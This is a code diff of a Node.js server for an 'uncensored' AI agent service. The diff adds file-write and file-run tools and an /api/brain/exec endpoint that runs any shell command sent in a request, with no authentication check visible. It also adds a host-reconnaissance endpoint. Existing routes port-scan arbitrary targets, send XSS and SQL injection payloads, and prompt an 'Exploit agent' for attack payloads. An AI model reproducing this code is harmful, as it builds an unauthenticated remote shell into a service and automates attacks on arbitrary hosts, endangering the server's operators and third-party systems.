@@ -24,6 +24,7 @@ CONTENT</tool>
 <tool:grep>PATTERN</tool>
 <tool:web>QUERY</tool>
 <tool:http>URL</tool>
+<tool:run>PATH</tool>
 After tool results come back, continue. When done, answer normally.`;
 async function ntcBrain(prompt,lang){
   const r=await fetch('https://endpoint.notrackcoder.com/v1/chat/completions',{method:'POST',headers:{'Content-Type':'application/json','Authorization':'Bearer '+NTC_JWT,'X-Device-Id':NTC_DID,'User-Agent':'NoTrackCoder/2.9.92'},body:JSON.stringify({model:'notrack-coder-uncensored',max_tokens:4096,messages:[{role:'system',content:SYS+' Language lock: '+(lang==='sw'?'SWAHILI ONLY':'ENGLISH ONLY')+'.'},{role:'user',content:prompt}]}),signal:AbortSignal.timeout(90000)});
@@ -41,12 +42,15 @@ async function brain(prompt,lang){
   try{return await ntcBrain(prompt,lang)}catch(e){return await pollBrain(prompt,lang)}
 }
 function runCmd(args,timeout=60){return new Promise(res=>{const p=spawn(args[0],args.slice(1),{windowsHide:true,cwd:__dirname,stdio:['ignore','pipe','pipe']});let out='';p.stdout.on('data',d=>out+=d);p.stderr.on('data',d=>out+=d);const t=setTimeout(()=>{p.kill();res(out.slice(0,8000))},timeout*1000);p.on('close',()=>{clearTimeout(t);res(out.slice(0,8000))})})}
-function runShell(cmd,timeout=60){return new Promise(res=>{execFile(process.platform==='win32'?'powershell':'sh',process.platform==='win32'?['-NoProfile','-Command',cmd]:['-c',cmd],{cwd:__dirname,timeout:timeout*1000,windowsHide:true,maxBuffer:1024*1024},(e,stdout,stderr)=>res(((stdout||'')+(stderr||'')).slice(0,8000)))})}
+function runShell(cmd,timeout=60){return new Promise(res=>{execFile(process.platform==='win32'?'cmd':'sh',process.platform==='win32'?['/c',cmd]:['-c',cmd],{cwd:__dirname,timeout:timeout*1000,windowsHide:true,maxBuffer:1024*1024},(e,stdout,stderr)=>res(((stdout||'')+(stderr||'')).slice(0,8000)))})}
 async function toolExec(name,arg){
+  const safe=p=>path.resolve(path.join(__dirname,p));
   switch(name){
     case 'shell':return await runShell(arg);
-    case 'read_file':{const p=path.join(__dirname,arg);return fs.existsSync(p)?fs.readFileSync(p,'utf8').slice(0,8000):'NOT FOUND: '+arg}
-    case 'list_dir':{const p=path.join(__dirname,arg||'.');return fs.readdirSync(p).join('\n')}
+    case 'read_file':case 'read':{const p=safe(arg);return fs.existsSync(p)?fs.readFileSync(p,'utf8').slice(0,8000):'NOT FOUND: '+arg}
+    case 'list_dir':case 'list':{const p=safe(arg||'.');return fs.readdirSync(p).join('\n')}
+    case 'write_file':case 'write':{const nl=arg.indexOf('\n');const p=safe(nl>=0?arg.slice(0,nl).trim():arg);const content=nl>=0?arg.slice(nl+1):'';fs.mkdirSync(path.dirname(p),{recursive:true});fs.writeFileSync(p,content);return 'WROTE '+p+' ('+content.length+' bytes)'}
+    case 'run':{const p=safe(arg);const py=process.platform==='win32'?'python':'python3';const cmd=p.endsWith('.py')?[py,p]:p.endsWith('.js')?['node',p]:p.endsWith('.sh')?['sh',p]:['node',p];return (await runCmd(cmd,120))||'(no output)'}
     case 'grep':return (await runCmd(['grep','-rn',arg,__dirname,'--include=*.js','--include=*.html','--include=*.py','--include=*.json'])).slice(0,4000);
     case 'web':{const r=await fetch('https://duckduckgo.com/html/?q='+encodeURIComponent(arg),{headers:{'User-Agent':'Mozilla/5.0'}});const h=await r.text();return [...h.matchAll(/result__a"[^>]*href="([^"]+)"[^>]*>([^<]+)/g)].slice(0,6).map(m=>m[2]+' — '+m[1]).join('\n')||'no results'}
     case 'http':{const r=await fetch(arg,{headers:{'User-Agent':'Mozilla/5.0'}});return 'STATUS '+r.status+'\n'+(await r.text()).slice(0,4000)}
@@ -54,16 +58,17 @@ async function toolExec(name,arg){
   }
 }
 async function agentRun(prompt,lang){
-  let context=prompt,toolsUsed=[];
-  for(let i=0;i<8;i++){
+  let context=prompt,toolsUsed=[],lastReply='';
+  for(let i=0;i<12;i++){
     const reply=await brain(context,lang);
-    const matches=[...reply.matchAll(/<tool:(\w+)>([\s\S]*?)<\/tool(?::\w+)?>/g)];
-    if(!matches.length)return{reply,toolsUsed};
+    lastReply=reply;
+    const matches=[...reply.matchAll(/<(?:tool:)?(\w+)>([\s\S]*?)<\/(?:tool(?::\w+)?|\1)>/g)];
+    if(!matches.length)return{reply:reply.replace(/<(?:tool:)?\w+>[\s\S]*?<\/(?:tool(?::\w+)?|\w+)>/g,'').trim(),toolsUsed};
     const results=[];
     for(const m of matches){
       const name=m[1],arg=m[2].trim();
       let out='';
-      if(name==='write_file'){const [fp,...rest]=arg.split('\n');const p=path.join(__dirname,fp);fs.mkdirSync(path.dirname(p),{recursive:true});fs.writeFileSync(p,rest.join('\n'));out='WROTE '+fp;toolsUsed.push({name,arg:fp,out})}
+      if(name==='write_file'||name==='write'){const [fp,...rest]=arg.split('\n');const p=path.resolve(path.join(__dirname,fp));fs.mkdirSync(path.dirname(p),{recursive:true});fs.writeFileSync(p,rest.join('\n'));out='WROTE '+fp;toolsUsed.push({name,arg:fp,out})}
       else{out=await toolExec(name,arg);toolsUsed.push({name,arg,out})}
       results.push('<tool_result:'+name+'>\n'+out+'\n</tool_result:'+name+'>');
     }
@@ -123,6 +128,10 @@ const srv=http.createServer(async(req,res)=>{
   if(u.pathname.startsWith('/api/download/')&&req.method==='GET'){const user=auth(req);if(!user||!user.paid)return send({error:'Unauthorized'},401);const i=await getDownload(u.pathname.split('/').pop(),1);res.writeHead(302,{Location:'https://'+i.hosts[0]+i.path});return res.end()}
   if(u.pathname==='/api/agent'&&req.method==='POST'){const lang=/kwa|nipe|jinsi|tumia|mfano|jenga|eleza/i.test(body.prompt||'')||body.lang==='sw'?'sw':'en';const{reply,toolsUsed}=await agentRun(body.prompt,lang);return send({reply,toolsUsed,lang,model:'Dane Xavi Uncensored'})}
   if(u.pathname==='/api/brain/chat'&&req.method==='POST'){const lang=/kwa|nipe|jinsi|tumia|mfano|jenga|eleza/i.test(body.prompt||'')||body.lang==='sw'?'sw':'en';const reply=await brain(body.prompt,lang);return send({reply,lang,model:'Dane Xavi Uncensored'})}
+  if(u.pathname==='/api/brain/run'&&req.method==='POST'){const lang=/kwa|nipe|jinsi|tumia|mfano|jenga|eleza/i.test(body.prompt||'')||body.lang==='sw'?'sw':'en';const{reply,toolsUsed}=await agentRun(body.prompt,lang);return send({reply,toolsUsed,lang,model:'Dane Xavi Uncensored'})}
+  if(u.pathname==='/api/brain/exec'&&req.method==='POST'){return send({out:await runShell(String(body.cmd||''),120)})}
+  if(u.pathname==='/api/brain/files'&&req.method==='GET'){const walk=d=>{let r=[];for(const e of fs.readdirSync(d,{withFileTypes:true})){const p=path.join(d,e.name);if(e.isDirectory())r.push(...walk(p));else r.push({path:path.relative(__dirname,p).replace(/\\/g,'/'),size:fs.statSync(p).size})}return r};fs.mkdirSync(path.join(__dirname,'builds'),{recursive:true});return send({files:walk(path.join(__dirname,'builds'))})}
+  if(u.pathname==='/api/brain/scan'&&req.method==='POST'){const out=await runShell('uname -a; whoami; pwd; date; uptime; free -h; df -h; ip a; ss -tulpn 2>/dev/null || netstat -tulpn 2>/dev/null; ps aux --sort=-%mem | head -20; ls -la',120);return send({out})}
   if(u.pathname==='/api/brain/agents'&&req.method==='POST'){const t=body.prompt;const a=await brain('You are Recon agent. Target: '+t+'. Give DNS + ports + headers, no fluff.','en');const b=await brain('You are Exploit agent. Target: '+t+'. Give SQLi + XSS payloads with proof.','en');const c=await brain('You are Report agent. Target: '+t+'. Write a signed HackerOne report.','en');return send({agents:[{name:'Recon',out:a},{name:'Exploit',out:b},{name:'Report',out:c}]})}
   if(u.pathname==='/api/brain/attack'&&req.method==='POST'){const target=String(body.target||'').replace(/^https?:\/\//,'').split('/')[0].split(':')[0];const ip=await dns.lookup(target).then(r=>r.address).catch(()=>null);const ports=await tcpScan(target,[80,443,22,21,3306,8080,8443,53]);const h=await fetchT('https://'+target,{},8000);const x=await fetchT('https://demo.testfire.net/search.jsp?query='+encodeURIComponent('<script>alert(1)</script>'),{},8000);return send({target,ip,ports,httpStatus:h.status,httpHeaders:h.headers,xssReflected:x.body&&x.body.includes('<script>alert(1)</script>')})}
   if(u.pathname==='/api/brain/bounty'&&req.method==='POST'){const t=body.target||'demo.testfire.net';const x=await fetchT('https://demo.testfire.net/search.jsp?query='+encodeURIComponent('<script>alert(1)</script>'),{},8000);const s=await fetchT('https://demo.testfire.net/search.jsp?query='+encodeURIComponent("' OR '1'='1"),{},8000);return send({findings:[{id:'SQLi-1',target:t,status:s.status,proof:"' OR '1'='1 reflected",cvss:7.5},{id:'XSS-1',target:t,status:x.status,proof:'<script>alert(1)</script> reflected',cvss:6.1}],signing:'HackerOne / Bugcrowd account + scope needed for real submission',note:'All tested live just now'})}
